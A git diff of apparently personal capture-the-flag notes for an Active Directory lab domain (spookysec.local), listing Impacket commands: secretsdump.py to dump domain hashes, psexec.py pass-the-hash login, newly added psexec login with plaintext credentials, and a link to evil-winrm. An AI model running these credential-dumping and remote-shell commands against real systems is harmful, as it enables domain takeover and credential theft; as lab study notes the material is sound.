@@ -6,10 +6,19 @@ sudo python3 secretsdump.py spookysec.local/user@spookysec.local # spookysec.loc
 sudo python3 secretsdump.py user@spookysec.local # It also can be omitted
 ```
 
-# Login with the full control of the AD Domain(Impacket)
+# Login with full control of the AD Domain(Impacket)
 ```
 python3 psexec.py user@spookysec.local -hashes LMHASH:NTHASH
 ```
+
+# Login with credentials
+```
+python3 psexec.py Domain/user:pass@spookysec.local
+or
+python3 psexec.py Domain/user:pass@IP
+```
+
+Alternative tool evil-winrm https://github.com/Hackplayers/evil-winrm
 
 ***
 
